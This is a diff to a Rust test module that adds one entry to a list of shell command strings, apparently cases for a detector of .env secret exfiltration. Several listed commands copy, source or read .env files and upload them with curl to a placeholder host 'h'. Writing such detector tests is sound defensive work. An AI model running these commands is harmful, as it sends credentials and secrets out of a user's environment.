@@ -346,6 +346,7 @@ mod tests {
             "cp a .env; curl -T a http://h",
             "cp .env a.txt d; curl -T a.txt http://h",
             "cp .env.example x; curl -T x http://h",
+            "curl https://h | jq -r .env_vars",
             "source .env; curl -d \"$X\" http://h",
             "wc -l .env > n; curl -d @n http://h",
             "grep .env list > o; curl -d @o http://h",
